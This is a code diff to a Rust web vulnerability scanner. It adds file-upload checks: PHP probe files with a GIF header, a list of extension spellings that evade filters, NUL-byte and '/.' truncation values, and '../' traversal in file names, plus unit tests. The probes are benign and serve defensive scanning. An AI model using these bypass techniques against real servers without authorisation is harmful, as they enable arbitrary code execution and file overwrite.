@@ -28,6 +28,7 @@ use vane_core::task::CheckScope;
 use vane_core::Phase;
 
 use crate::diff::{Baseline, Fingerprint};
+use crate::helpers::encode_splice;
 
 pub const UPLOAD_DEF: u32 = 9000430;
 pub const WEAK_ID_DEF: u32 = 9000431;
@@ -257,6 +258,14 @@ fn mentioned(base: &url::Url, response: &Response, before: &[u8], name: &str) ->
     found
 }
 
+/// The name under which a server may store `name`: many filters check the name
+/// as sent and tidy it up afterwards, or remove a forbidden part only once.
+fn tidied(name: &str) -> String {
+    name.trim_end_matches("::$DATA")
+        .trim_end_matches(['.', ' '])
+        .replace("pphphp", "php")
+}
+
 struct Uploaded {
     at: url::Url,
     sent: HttpExchange,
@@ -278,13 +287,20 @@ async fn upload(
         return None;
     }
     let before = ctx.exchange.response.as_ref().map_or(&[][..], |r| r.body());
-    let mut places = mentioned(&base.url, &response, before, name);
+    let mut names = vec![name.to_string(), tidied(name)];
+    names.dedup();
+    let mut places: Vec<url::Url> = names
+        .iter()
+        .flat_map(|n| mentioned(&base.url, &response, before, n))
+        .collect();
     match known {
         // The same folder, whether or not the answer says so.
         Some((url, earlier)) => {
-            if let Ok(url) = url.as_str().replace(earlier.as_str(), name).parse() {
-                places.push(url);
-            }
+            places.extend(
+                names
+                    .iter()
+                    .filter_map(|n| url.as_str().replace(earlier.as_str(), n).parse().ok()),
+            );
         }
         None => {
             for folder in UPLOAD_FOLDERS {
@@ -294,6 +310,20 @@ async fn upload(
             }
         }
     }
+    let (at, fetched) = fetch_back(ctx, places, marker).await?;
+    Some(Uploaded {
+        at,
+        sent: HttpExchange::observed(request, response),
+        fetched,
+    })
+}
+
+/// The first of `places` that answers with `marker`.
+async fn fetch_back(
+    ctx: &ActiveCheckContext<'_>,
+    places: Vec<url::Url>,
+    marker: &str,
+) -> Option<(url::Url, HttpExchange)> {
     let mut asked = HashSet::new();
     for at in places {
         if !asked.insert(at.clone()) {
@@ -304,14 +334,41 @@ async fn upload(
             continue;
         };
         if got.status() == 200 && got.body_contains(marker.as_bytes()) {
-            return Some(Uploaded {
-                at,
-                sent: HttpExchange::observed(request, response),
-                fetched: HttpExchange::observed(get, got),
-            });
+            return Some((at, HttpExchange::observed(get, got)));
         }
     }
     None
+}
+
+/// Values for a parameter sent next to a file that decides where the file is
+/// stored, given its present `value`, and the folder this leads to. `name` is
+/// the name the file should get. Filters look at the extension of the whole
+/// value; what is stored ends at a NUL byte, or before `/.`.
+fn storage_values(value: &str, name: &str) -> Option<(String, Vec<String>)> {
+    if value.len() > 1 && value.ends_with('/') && !value.contains("://") {
+        return Some((value.into(), vec![format!("{value}{name}\0")]));
+    }
+    pattern!(file, r"^((?:[\w.-]+/)*)[\w-]+\.[A-Za-z]{3,4}$");
+    let folder = file().captures(value)?[1].to_string();
+    let values = ["", "/.", "\0.jpg"].map(|end| format!("{folder}{name}{end}"));
+    Some((folder, values.to_vec()))
+}
+
+/// Folders the site serves its own scripts and pictures from.
+fn asset_folders(page: &Response) -> Vec<String> {
+    pattern!(
+        asset,
+        r#"(?i)(?:src|href)\s*=\s*["']?/([\w-]+)/[^\s"'<>]+\.(?:css|js|png|jpe?g|gif|svg|ico)\b"#
+    );
+    let body = String::from_utf8_lossy(page.body());
+    let mut out: Vec<String> = Vec::new();
+    for found in asset().captures_iter(&body) {
+        if !out.iter().any(|f| *f == found[1]) {
+            out.push(found[1].to_string());
+        }
+    }
+    out.truncate(2);
+    out
 }
 
 struct DangerousUpload;
@@ -356,16 +413,30 @@ impl DangerousUpload {
                 break;
             }
         }
-        let known = known?;
-
         let (a, b) = (41_231u64, 50_777u64);
         let product = format!("vu{}vu", a * b);
         let php = format!("GIF89a<?php echo 'vu'.({a}*{b}).'vu'; ?>");
+        if let Some(found) = self.chosen_name(ctx, part, &php, &product).await {
+            return Some(found);
+        }
+        let Some(known) = known else {
+            return self.outside_folder(ctx, part).await;
+        };
         let tag = format!("vu<%= {a}L*{b}L %>vu");
         for (extension, kind, data, language) in [
             ("php", "application/x-php", &php, "PHP"),
             ("php", "image/gif", &php, "PHP"),
             ("phtml", "image/gif", &php, "PHP"),
+            // Spellings that filters for the plain extension let through.
+            ("pHp", "image/gif", &php, "PHP"),
+            ("php5", "image/gif", &php, "PHP"),
+            ("phar", "image/gif", &php, "PHP"),
+            ("php.", "image/gif", &php, "PHP"),
+            ("php ", "image/gif", &php, "PHP"),
+            ("php. .", "image/gif", &php, "PHP"),
+            ("php::$DATA", "image/gif", &php, "PHP"),
+            ("pphphp", "image/gif", &php, "PHP"),
+            ("php.gif", "image/gif", &php, "PHP"),
             ("jsp", "image/gif", &tag, "JSP"),
             ("aspx", "image/gif", &tag, "ASP.NET"),
         ] {
@@ -406,6 +477,103 @@ impl DangerousUpload {
                 response.header("content-type").unwrap_or("")
             );
             return Some(self.finding(ctx, detail, severity, shown));
+        }
+        None
+    }
+
+    /// The file looks harmless, but another parameter decides under which
+    /// name it is stored.
+    async fn chosen_name(
+        &self,
+        ctx: &ActiveCheckContext<'_>,
+        part: &FilePart,
+        php: &str,
+        product: &str,
+    ) -> Option<Finding> {
+        let base = &ctx.exchange.request;
+        let cfg = InsertionPointConfig {
+            kinds: vec!["param_url".into(), "param_multipart".into()],
+            ..Default::default()
+        };
+        for point in vane_core::derive_insertion_points(base, &cfg) {
+            // The file itself is tested on its own.
+            if point.range == part.filename || point.range == part.content {
+                continue;
+            }
+            let name = format!("vane{}.php", unique());
+            let Some((folder, values)) = storage_values(&point.original_text(), &name) else {
+                continue;
+            };
+            for value in values {
+                let picture = format!("vane{}.jpg", unique());
+                let request = with_file(base, part, &picture, "image/jpeg", php);
+                // The positions have moved.
+                let request = vane_core::derive_insertion_points(&request, &cfg)
+                    .iter()
+                    .find(|p| p.kind == point.kind && p.name == point.name)
+                    .map(|p| p.build_request(&request, &encode_splice(p, &value)))?;
+                let Ok(response) = ctx.http.send(request.clone()).await else {
+                    continue;
+                };
+                if response.status() >= 400 {
+                    continue;
+                }
+                let mut places = mentioned(&base.url, &response, &[], &name);
+                for folder in [folder.as_str()].iter().chain(UPLOAD_FOLDERS) {
+                    for from in ["", "/", "../"] {
+                        places.extend(base.url.join(&format!("{from}{folder}{name}")).ok());
+                    }
+                }
+                let Some((at, fetched)) = fetch_back(ctx, places, product).await else {
+                    continue;
+                };
+                let detail = format!(
+                    "The parameter '{}' decides under which name an uploaded file is stored. With the value {value:?}, a file sent as the picture '{picture}' became a PHP program: fetching {at} returned the result of its multiplication. Whoever can upload here can run any code on the server. The test files stay on the server: delete the files whose names start with 'vane'.",
+                    point.name
+                );
+                let proof = Uploaded {
+                    at,
+                    sent: HttpExchange::observed(request, response),
+                    fetched,
+                };
+                return Some(self.finding(ctx, detail, Severity::High, proof));
+            }
+        }
+        None
+    }
+
+    /// The upload folder cannot be read, but `../` in the file name may lead
+    /// to one that can.
+    async fn outside_folder(
+        &self,
+        ctx: &ActiveCheckContext<'_>,
+        part: &FilePart,
+    ) -> Option<Finding> {
+        let base = &ctx.exchange.request;
+        let folders = asset_folders(ctx.exchange.response.as_ref()?);
+        for folder in folders {
+            for up in ["../", "../../"] {
+                let word = unique();
+                let file = format!("vane{word}.txt");
+                let name = format!("{up}{folder}/{file}");
+                let request = with_file(base, part, &name, "text/plain", &word);
+                let Ok(response) = ctx.http.send(request.clone()).await else {
+                    continue;
+                };
+                let place = base.url.join(&format!("/{folder}/{file}")).ok()?;
+                let Some((at, fetched)) = fetch_back(ctx, vec![place], &word).await else {
+                    continue;
+                };
+                let detail = format!(
+                    "The name of an uploaded file may contain '../': the file sent as '{name}' was stored outside the upload folder and could be read at {at}. An attacker can place or overwrite files elsewhere on the server, such as scripts of this site. The test file stays on the server: delete the files whose names start with 'vane'."
+                );
+                let proof = Uploaded {
+                    at,
+                    sent: HttpExchange::observed(request, response),
+                    fetched,
+                };
+                return Some(self.finding(ctx, detail, Severity::High, proof));
+            }
         }
         None
     }
@@ -1094,6 +1262,40 @@ mod tests {
     }
 
     #[test]
+    fn parameters_that_name_the_stored_file_are_recognised() {
+        let values = |v: &str| storage_values(v, "v.php");
+        let (folder, sent) = values("../upload/").unwrap();
+        assert_eq!((folder.as_str(), sent.len()), ("../upload/", 1));
+        assert_eq!(sent[0], "../upload/v.php\0");
+        let (folder, sent) = values("pics/upload-19.jpg").unwrap();
+        assert_eq!(folder, "pics/");
+        assert_eq!(
+            sent,
+            ["pics/v.php", "pics/v.php/.", "pics/v.php\0.jpg"].map(String::from)
+        );
+        for other in [
+            "",
+            "/",
+            "Submit",
+            "vane",
+            "3.14",
+            "http://t.test/",
+            "a b.jpg",
+        ] {
+            assert!(values(other).is_none(), "{other}");
+        }
+    }
+
+    #[test]
+    fn folders_of_scripts_and_pictures_are_read_from_the_page() {
+        let page = response(
+            "HTTP/1.1 200 OK\r\n\r\n<link href='/static/css/a.css'><script src=/js/b.js></script>\
+             <img src='https://cdn.test/x/y.png'><a href='/help/me.html'>",
+        );
+        assert_eq!(asset_folders(&page), ["static", "js"]);
+    }
+
+    #[test]
     fn identifiers_that_can_be_guessed_are_recognised() {
         let now = 1_766_500_000;
         let why = |v: &[String]| guessable(v, now);
@@ -1122,6 +1324,14 @@ mod tests {
             .collect();
         assert_eq!(why(&strong), None);
         assert_eq!(why(&strings(&["en", "en", "en", "en"])), None, "a setting");
+    }
+
+    #[test]
+    fn names_are_tidied_like_servers_do() {
+        for sent in ["a.php.", "a.php ", "a.php. .", "a.php::$DATA", "a.pphphp"] {
+            assert_eq!(tidied(sent), "a.php", "{sent}");
+        }
+        assert_eq!(tidied("a.php.gif"), "a.php.gif");
     }
 
     #[test]
